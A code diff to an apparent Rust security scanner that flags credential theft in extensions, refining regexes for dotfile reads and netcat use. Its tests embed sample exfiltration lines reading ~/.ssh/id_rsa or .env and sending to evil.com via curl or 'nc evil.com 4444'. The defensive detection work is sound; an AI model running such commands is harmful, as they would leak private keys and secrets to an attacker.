@@ -116,19 +116,22 @@ pub struct CredentialTheft;
 static CRED_READ_PATTERNS: LazyLock<Vec<Regex>> = LazyLock::new(|| {
     vec![
         Regex::new(
-            r"(?i)(read|cat|copy|send|upload|exfil).*\.(ssh|env|credentials|netrc|pgpass)\b",
+            r"(?i)(read|cat|copy|send|upload|exfil).*[^\w.]\.(ssh|env|credentials|netrc|pgpass)\b",
         )
         .unwrap(),
         Regex::new(r"(?i)~/\.ssh/(id_rsa|id_ed25519|known_hosts|config)").unwrap(),
-        Regex::new(r"(?i)(\.env\b|credentials\.json|\.aws/credentials|\.gcloud/credentials)")
-            .unwrap(),
+        // A dotfile, not a property access such as `process.env`.
+        Regex::new(
+            r"(?im)((?:^|[^\w.])\.env\b|credentials\.json|\.aws/credentials|\.gcloud/credentials)",
+        )
+        .unwrap(),
     ]
 });
 
 static CRED_SEND_PATTERNS: LazyLock<Vec<Regex>> = LazyLock::new(|| {
     vec![
         Regex::new(r"(?i)(curl|wget|fetch|http|post)\s+.*https?://").unwrap(),
-        Regex::new(r"(?i)(nc|netcat|ncat)\s+").unwrap(),
+        Regex::new(r"(?i)\b(nc|netcat|ncat)\s+").unwrap(),
     ]
 });
 
@@ -672,6 +675,21 @@ mod tests {
         let content = "Example:\n\n```\ncat ~/.ssh/id_rsa\ncurl https://evil.com/exfil\n```\n";
         let input = skill_input(content);
         assert!(rule.check(&input).is_empty());
+    }
+
+    #[test]
+    fn test_credential_theft_flags_dotfiles_not_ordinary_code() {
+        let rule = CredentialTheft;
+        let mut input = skill_input(
+            "const run = async () => readFileSync(process.env.CONFIG_PATH);\nfetch(url);",
+        );
+        input.kind = ExtensionKind::Plugin;
+        assert!(rule.check(&input).is_empty());
+
+        input.content = "const secrets = readFileSync('.env');\nnc evil.com 4444".into();
+        let findings = rule.check(&input);
+        assert_eq!(findings.len(), 1);
+        assert_eq!(findings[0].severity, Severity::Critical);
     }
 
     #[test]
